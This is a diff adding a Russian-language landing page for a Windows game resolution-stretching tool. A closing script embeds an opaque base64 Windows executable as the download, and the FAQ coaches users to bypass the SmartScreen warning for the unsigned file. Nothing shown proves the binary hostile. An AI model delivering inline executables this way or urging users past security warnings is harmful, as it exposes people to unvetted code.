+        <h3>Откат и тест 15 сек</h3>
+        <p>Не понравилось — «Откатить всё» за один клик. Или включи тест: через 15 секунд разрешение вернётся само.</p>
+      </div>
+      <div class="fcard reveal">
+        <div class="fcard-icon">★</div>
+        <h3>Избранное и герцовка</h3>
+        <p>Сохраняй нужные разрешения в избранное. Выбирай нужную частоту обновления из списка доступных.</p>
+      </div>
+      <div class="fcard reveal">
+        <div class="fcard-icon">🖥</div>
+        <h3>Несколько мониторов</h3>
+        <p>Поддержка нескольких дисплеев — выбери нужный монитор и настрой каждый отдельно.</p>
+      </div>
+      <div class="fcard reveal">
+        <div class="fcard-icon">⌨</div>
+        <h3>Командная строка</h3>
+        <p>Введи <code>--apply 1440x1080</code> — и ты растянут. Создай ярлык для мгновенного запуска с параметрами.</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- GAMES -->
+<section id="games" style="background:var(--bg2)">
+  <div class="container">
+    <div class="section-label reveal">Растяжка для игр</div>
+    <div class="section-title reveal">Какие игры<br>поддерживают растяжку</div>
+    <div class="section-sub reveal">Инструмент меняет разрешение рабочего стола, а игра в безрамочном окне заполняет его автоматически. Большинство игр растягиваются без каких-либо настроек.</div>
+
+    <div class="filter-bar reveal">
+      <button class="filter-btn active" onclick="filterGames('all',this)">Все</button>
+      <button class="filter-btn" onclick="filterGames('br',this)">Battle Royale</button>
+      <button class="filter-btn" onclick="filterGames('fps',this)">Шутеры</button>
+      <button class="filter-btn" onclick="filterGames('mob',this)">MOBA</button>
+      <button class="filter-btn" onclick="filterGames('sandbox',this)">Песочницы</button>
+      <button class="filter-btn" onclick="filterGames('surv',this)">Выживание</button>
+      <button class="filter-btn" onclick="filterGames('mobile',this)">Мобильные</button>
+      <button class="filter-btn" onclick="filterGames('other',this)">Другое</button>
+    </div>
+
+    <div class="games-grid" id="gamesGrid">
+
+      <div class="gcard reveal" data-g="cs" data-cat="fps">
+        <div class="gcard-top"><div class="gcard-icon">CS</div></div>
+        <div class="gcard-body">
+          <h3>Counter-Strike 2</h3>
+          <div class="genre">Тактический шутер · Valve</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Король стёрча. 4:3 растянутый на весь экран — классика киберспорта. В игре модели выглядят шире, хитбоксы удобнее.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="fn" data-cat="br">
+        <div class="gcard-top"><div class="gcard-icon">FN</div></div>
+        <div class="gcard-body">
+          <h3>Fortnite</h3>
+          <div class="genre">Battle Royale · Epic Games</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение рабочего стола в оконном и безрамочном режиме. Растяжение делает модели персонажей крупнее.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="val" data-cat="fps">
+        <div class="gcard-top"><div class="gcard-icon">VAL</div></div>
+        <div class="gcard-body">
+          <h3>Valorant</h3>
+          <div class="genre">Тактический шутер · Riot Games</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Работает в безрамочном окне. Стёрч разрешён — растягивай прямо через настройки Windows.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> или <strong>1280×960</strong></div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="rob" data-cat="sandbox">
+        <div class="gcard-top"><div class="gcard-icon">R</div></div>
+        <div class="gcard-body">
+          <h3>Roblox</h3>
+          <div class="genre">Песочница · Roblox Corporation</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">В оконном режиме подхватывает разрешение рабочего стола и корректно растягивается.</div>
+          <div class="rec">Рекомендуется: <strong>1280×960</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="rust" data-cat="surv">
+        <div class="gcard-top"><div class="gcard-icon">R</div></div>
+        <div class="gcard-body">
+          <h3>Rust</h3>
+          <div class="genre">Выживание · Facepunch Studios</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">В безрамочном окне подхватывает рабочий стол. Сторонние утилиты для стёрча больше не нужны — Windows растягивает сама.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="apex" data-cat="br">
+        <div class="gcard-top"><div class="gcard-icon">A</div></div>
+        <div class="gcard-body">
+          <h3>Apex Legends</h3>
+          <div class="genre">Battle Royale · Respawn / EA</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">В безрамочном окне подхватывает разрешение. Стабильная растяжка на 1440×1080.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="lol" data-cat="mob">
+        <div class="gcard-top"><div class="gcard-icon">LoL</div></div>
+        <div class="gcard-body">
+          <h3>League of Legends</h3>
+          <div class="genre">MOBA · Riot Games</div>
+          <div class="badge partial">◐ Оконный режим</div>
+          <div class="note">Работает в безрамочном окне. В полноэкранном режиме результат зависит от настроек клиента Riot — запускай через внутриигровые настройки.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> или <strong>1280×960</strong></div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="pubg" data-cat="br">
+        <div class="gcard-top"><div class="gcard-icon">P</div></div>
+        <div class="gcard-body">
+          <h3>PUBG: Battlegrounds</h3>
+          <div class="genre">Battle Royale · Krafton</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение в безрамочном окне. 1440×1080 — популярный выбор среди про-игроков.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="mc" data-cat="sandbox">
+        <div class="gcard-top"><div class="gcard-icon">MC</div></div>
+        <div class="gcard-body">
+          <h3>Minecraft</h3>
+          <div class="genre">Песочница · Mojang / Microsoft</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Java и Bedrock — обе версии подхватывают разрешение в безрамочном окне. Моды и шейдеры не мешают.</div>
+          <div class="rec">Рекомендуется: <strong>1280×960</strong> или <strong>1024×768</strong></div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="cod" data-cat="br">
+        <div class="gcard-top"><div class="gcard-icon">WZ</div></div>
+        <div class="gcard-body">
+          <h3>Call of Duty: Warzone</h3>
+          <div class="genre">Battle Royale · Activision</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение рабочего стола в безрамочном окне. 1440×1080 — стандарт стёрча.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="ow" data-cat="fps">
+        <div class="gcard-top"><div class="gcard-icon">OW</div></div>
+        <div class="gcard-body">
+          <h3>Overwatch 2</h3>
+          <div class="genre">Шутер · Blizzard</div>
+          <div class="badge partial">◐ Безрамочный</div>
+          <div class="note">В безрамочном окне растягивается. Полноэкранный режим использует собственные настройки — переключись на безрамочный.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="gta" data-cat="sandbox">
+        <div class="gcard-top"><div class="gcard-icon">GT</div></div>
+        <div class="gcard-body">
+          <h3>GTA V / Online</h3>
+          <div class="genre">Песочница · Rockstar Games</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">В безрамочном окне растягивается на весь экран. Работает в GTA V и GTA Online.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> или <strong>1280×960</strong></div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="r6" data-cat="fps">
+        <div class="gcard-top"><div class="gcard-icon">R6</div></div>
+        <div class="gcard-body">
+          <h3>Rainbow Six Siege</h3>
+          <div class="genre">Тактический шутер · Ubisoft</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Работает в безрамочном окне. Многие про-игроки используют стёрч 4:3.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="rocket" data-cat="other">
+        <div class="gcard-top"><div class="gcard-icon">⚡</div></div>
+        <div class="gcard-body">
+          <h3>Rocket League</h3>
+          <div class="genre">Аркада · Psyonix</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение рабочего стола в безрамочном окне.</div>
+          <div class="rec">Рекомендуется: <strong>1680×1050</strong> (16:10)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="tarkov" data-cat="surv">
+        <div class="gcard-top"><div class="gcard-icon">TK</div></div>
+        <div class="gcard-body">
+          <h3>Escape from Tarkov</h3>
+          <div class="genre">Выживание · Battlestate Games</div>
+          <div class="badge partial">◐ Безрамочный</div>
+          <div class="note">Переключи на безрамочный оконный режим — игра подхватит разрешение рабочего стола.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="cross" data-cat="other">
+        <div class="gcard-top"><div class="gcard-icon">XS</div></div>
+        <div class="gcard-body">
+          <h3>Crossfire</h3>
+          <div class="genre">Шутер · Smilegate</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Классический FPS — подхватывает разрешение рабочего стола в окне.</div>
+          <div class="rec">Рекомендуется: <strong>1280×960</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="destiny" data-cat="fps">
+        <div class="gcard-top"><div class="gcard-icon">D2</div></div>
+        <div class="gcard-body">
+          <h3>Destiny 2</h3>
+          <div class="genre">Шутер · Bungie</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">В безрамочном окне подхватывает разрешение. Стабильная растяжка.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="cyber" data-cat="other">
+        <div class="gcard-top"><div class="gcard-icon">CP</div></div>
+        <div class="gcard-body">
+          <h3>Cyberpunk 2077</h3>
+          <div class="genre">RPG · CD Projekt Red</div>
+          <div class="badge partial">◐ Безрамочный</div>
+          <div class="note">Подхватывает разрешение в безрамочном окне. Растяжение для более широкого обзора.</div>
+          <div class="rec">Рекомендуется: <strong>1680×1050</strong> (16:10)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="brawl" data-cat="other">
+        <div class="gcard-top"><div class="gcard-icon">B</div></div>
+        <div class="gcard-body">
+          <h3>Brawlhalla</h3>
+          <div class="genre">Файтинг · Blue Mammoth</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение рабочего стола. 2D-игра растягивается автоматически.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="civ6" data-cat="other">
+        <div class="gcard-top"><div class="gcard-icon">C6</div></div>
+        <div class="gcard-body">
+          <h3>Sid Meier's Civilization VI</h3>
+          <div class="genre">Стратегия · Firaxis Games</div>
+          <div class="badge full">✓ Полная растяжка</div>
+          <div class="note">Подхватывает разрешение в безрамочном окне. Растяжение для широкого обзора поля боя.</div>
+          <div class="rec">Рекомендуется: <strong>1920×1440</strong> или <strong>1680×1050</strong></div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="pubgM" data-cat="mobile">
+        <div class="gcard-top"><div class="gcard-icon">PM</div></div>
+        <div class="gcard-body">
+          <h3>PUBG Mobile (BlueStacks)</h3>
+          <div class="genre">Battle Royale · Krafton (эмулятор)</div>
+          <div class="badge full">✓ Через эмулятор</div>
+          <div class="note">Работает через BlueStacks или LDPlayer. Настрой разрешение эмулятора под растяжку.</div>
+          <div class="rec">Рекомендуется: <strong>1440×1080</strong> (4:3)</div>
+        </div>
+      </div>
+
+      <div class="gcard reveal" data-g="apexM" data-cat="mobile">
+        <div class="gcard-top"><div class="gcard-icon">AM</div></div>
+        <div class="gcard-body">
+          <h3>Apex Legends Mobile</h3>
+          <div class="genre">Battle Royale · Respawn (эмулятор)</div>
+          <div class="badge full">✓ Через эмулятор</div>
+          <div class="note">Работает через BlueStacks или LDPlayer. Разрешение эмулятора подхватит рабочий стол.</div>
+          <div class="rec">Рекомендуется: <strong>1280×960</strong> (4:3)</div>
+        </div>
+      </div>
+
+    </div>
+
+    <p class="reveal" style="margin-top:28px;font-size:14px;color:var(--dim);text-align:center">Растяжка работает с любой игрой, использующей безрамочный или оконный полноэкранный режим. Для эксклюзивного полноэкранного режима игра подхватывает разрешение из собственных настроек.</p>
+  </div>
+</section>
+
+<!-- FORMATS -->
+<section id="formats">
+  <div class="container">
+    <div class="section-label reveal">Пресеты</div>
+    <div class="section-title reveal">Все популярные форматы</div>
+    <div class="section-sub reveal">Выбери нужное соотношение сторон. Растяжка 4:3 — самый популярный выбор среди киберспортсменов.</div>
+    <div class="fmt-grid">
+      <div class="fmt-card hit reveal">
+        <div class="hit-badge">★ ХИТ</div>
+        <h3>4 : 3</h3>
+        <div class="ratio-desc">Классическая растяжка для CS2, Valorant и турниров</div>
+        <div class="fmt-chips">
+          <span class="fmt-chip">640×480</span>
+          <span class="fmt-chip">800×600</span>
+          <span class="fmt-chip">1024×768</span>
+          <span class="fmt-chip">1152×864</span>
+          <span class="fmt-chip">1280×960</span>
+          <span class="fmt-chip">1440×1080</span>
+        </div>
+        <div class="fmt-extra">Растягивается на весь экран → модели крупнее, хитбоксы удобнее.</div>
+      </div>
+      <div class="fmt-card reveal">
+        <h3>16 : 9</h3>
+        <div class="ratio-desc">Стандартное широкоэкранное разрешение</div>
+        <div class="fmt-chips">
+          <span class="fmt-chip">1280×720</span>
+          <span class="fmt-chip">1366×768</span>
+          <span class="fmt-chip">1600×900</span>
+          <span class="fmt-chip">1920×1080</span>
+          <span class="fmt-chip">2560×1440</span>
+        </div>
+        <div class="fmt-extra">Подходит, когда нужен высокий FPS на мониторе с высоким разрешением.</div>
+      </div>
+      <div class="fmt-card reveal">
+        <h3>16 : 10</h3>
+        <div class="ratio-desc">Немного выше widescreen — комфортное поле зрения</div>
+        <div class="fmt-chips">
+          <span class="fmt-chip">1280×800</span>
+          <span class="fmt-chip">1440×900</span>
+          <span class="fmt-chip">1680×1050</span>
+          <span class="fmt-chip">1920×1200</span>
+          <span class="fmt-chip">2560×1600</span>
+        </div>
+        <div class="fmt-extra">Чуть больше вертикального поля зрения, чем у 16:9.</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- GPU -->
+<section id="gpu" style="background:var(--bg2)">
+  <div class="container">
+    <div class="section-label reveal">Видеокарты</div>
+    <div class="section-title reveal">Работает с любым GPU</div>
+    <div class="section-sub reveal">Программа автоматически определяет производителя и применяет оптимальный метод растяжки через CCD API.</div>
+    <div class="gpu-grid">
+      <div class="gpu-card nvidia reveal">
+        <div class="gpu-logo">NVIDIA</div>
+        <h3>GeForce / RTX / GTX</h3>
+        <p>Растяжка через GPU Scaling. Работает на всех современных GeForce с любой версией драйвера.</p>
+      </div>
+      <div class="gpu-card amd reveal">
+        <div class="gpu-logo">AMD</div>
+        <h3>Radeon / RX / APU</h3>
+        <p>GPU Scaling → Full Panel. Работает на Radeon HD 7000+ и всех APU с настольной графикой.</p>
+      </div>
+      <div class="gpu-card intel reveal">
+        <div class="gpu-logo">INTEL</div>
+        <h3>UHD / Iris / Arc</h3>
+        <p>Встроенная и дискретная графика Intel. Масштабирование «Растянуть на весь экран».</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- HOW IT WORKS -->
+<section>
+  <div class="container">
+    <div class="section-label reveal">Как это работает</div>
+    <div class="section-title reveal">Три шага до растяжки</div>
+    <div class="steps">
+      <div class="step reveal">
+        <h3>Выбери формат и разрешение</h3>
+        <p>4:3, 16:9 или 16:10 — открой вкладку нужного формата и выбери разрешение из списка.</p>
+      </div>
+      <div class="step reveal">
+        <h3>Нажми «Применить»</h3>
+        <p>Программа определит видеокарту, запишет растяжку через CCD API и поменяет разрешение рабочего стола.</p>
+      </div>
+      <div class="step reveal">
+        <h3>Запускай игру</h3>
+        <p>Игра в безрамочном окне подхватит разрешение и растянется на весь монитор без полос. Готово!</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- CLI -->
+<section id="cli" style="background:var(--bg2)">
+  <div class="container">
+    <div class="section-label reveal">Командная строка</div>
+    <div class="section-title reveal">Растяжка из терминала</div>
+    <div class="section-sub reveal">Создай ярлык на рабочем столе с нужными параметрами — растяжка одним кликом. Можно прописать в AutoHotKey или OBS.</div>
+    <div class="cli-block reveal">
+      <div class="cli-header"><span>▸ Копируй и вставляй</span></div>
+      <div class="cli-body">
+        <div class="cli-line">
+          <span class="prompt">C:\&gt;</span>
+          <code>ScreenStretchTool.exe --apply 1440x1080</code>
+          <button class="copy-btn" onclick="copyLine(this)">копировать</button>
+        </div>
+        <div class="cli-line">
+          <span class="prompt">C:\&gt;</span>
+          <code>ScreenStretchTool.exe --apply 1440x1080 --hz 240 --save</code>
+          <button class="copy-btn" onclick="copyLine(this)">копировать</button>
+        </div>
+        <div class="cli-line">
+          <span class="prompt">C:\&gt;</span>
+          <code>ScreenStretchTool.exe --apply 1280x960</code>
+          <button class="copy-btn" onclick="copyLine(this)">копировать</button>
+        </div>
+        <div class="cli-line">
+          <span class="prompt">C:\&gt;</span>
+          <code>ScreenStretchTool.exe --restore</code>
+          <button class="copy-btn" onclick="copyLine(this)">копировать</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- FAQ -->
+<section id="faq">
+  <div class="container">
+    <div class="section-label reveal">FAQ</div>
+    <div class="section-title reveal">Частые вопросы</div>
+    <div class="faq-list">
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Это бесплатно? Есть ли реклама или панели?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Полностью бесплатно, без рекламы, без встроенных браузеров и без панелей. EXE весит 69 КБ и содержит только сам функционал.</p></div></div>
+      </div>
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Нужны ли права администратора?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Нет. Программа работает от имени текущего пользователя и не требует повышения привилегий.</p></div></div>
+      </div>
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Почему SmartScreen ругается при запуске?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Файл не подписан цифровой подписью (для этого нужен дорогой сертификат). Это нормально — нажми «Подробнее» → «Выполнить в любом случае». В исходниках ты можешь проверить код сам.</p></div></div>
+      </div>
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Появились чёрные полосы по бокам — что делать?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Открой панель видеодрайвера и включи масштабирование на весь экран. В приложении есть встроенная кнопка «Панель видеокарты» и раздел «Помощь» с инструкциями для каждого производителя.</p></div></div>
+      </div>
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Работает на Windows 7 / 8?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Нет, только Windows 10 (сборка 10240+) и Windows 11. CCD API для растяжки недоступен на старых версиях.</p></div></div>
+      </div>
+      <div class="faq-item reveal" onclick="toggleFaq(this)">
+        <div class="faq-q">Можно вернуть всё как было?<span class="arrow">▾</span></div>
+        <div class="faq-a"><div class="faq-a-inner"><p>Да, всегда. Кнопка «Откатить всё» возвращает родное разрешение монитора. Тест 15 сек делает это автоматически. Через командную строку — <code>--restore</code>.</p></div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- CTA -->
+<section class="cta" style="background:var(--bg2)">
+  <div class="container">
+    <h2 class="reveal">Готов растянуть экран?</h2>
+    <p class="reveal">Скачай 69-килобайтный EXE и запусти — без установки, без рекламы, без головной боли.</p>
+    <a href="#" class="js-dl btn-primary reveal" download>⬇ Скачать Screen Stretch Tool</a>
+    <div class="cta-note reveal">Windows 10/11 · без установки · ~69 КБ</div>
+  </div>
+</section>
+
+<!-- FOOTER -->
+<footer>
+  <div class="container">
+    <p style="margin-bottom:6px">Screen Stretch Tool v1.0</p>
+    <p>Сделано для геймеров · <a href="#">GitHub</a> · Windows 10 / 11</p>
+  </div>
+</footer>
+
+<script>
+// NAV SCROLL
+const nav=document.getElementById('navbar');
+window.addEventListener('scroll',()=>{nav.classList.toggle('scrolled',window.scrollY>50)});
+
+// REVEAL
+const obs=new IntersectionObserver((entries)=>{entries.forEach(e=>{if(e.isIntersecting){e.target.classList.add('vis');obs.unobserve(e.target)}})},{threshold:.12});
+document.querySelectorAll('.reveal').forEach(el=>obs.observe(el));
+
+// FAQ
+function toggleFaq(item){item.classList.toggle('open')}
+
+// COPY CLI
+function copyLine(btn){
+  const code=btn.parentElement.querySelector('code');
+  navigator.clipboard.writeText(code.textContent).then(()=>{btn.textContent='скопировано ✓';setTimeout(()=>btn.textContent='копировать',1500)});
+}
+
+// GAME FILTER
+function filterGames(cat,btn){
+  document.querySelectorAll('.filter-btn').forEach(b=>b.classList.remove('active'));
+  btn.classList.add('active');
+  document.querySelectorAll('.gcard').forEach(c=>{
+    if(cat==='all'||c.dataset.cat===cat){c.style.display='';c.classList.remove('vis');setTimeout(()=>{obs.observe(c)},50)}
+    else{c.style.display='none'}
+  });
+}
+
+// CARD SPOTLIGHT
+document.querySelectorAll('.fcard').forEach(card=>{
+  card.addEventListener('mousemove',e=>{
+    const r=card.getBoundingClientRect();
+    card.style.setProperty('--mx',(e.clientX-r.left)+'px');
+    card.style.setProperty('--my',(e.clientY-r.top)+'px');
+  });
+});
+</script>
+
+
+<script>
+const APP_B64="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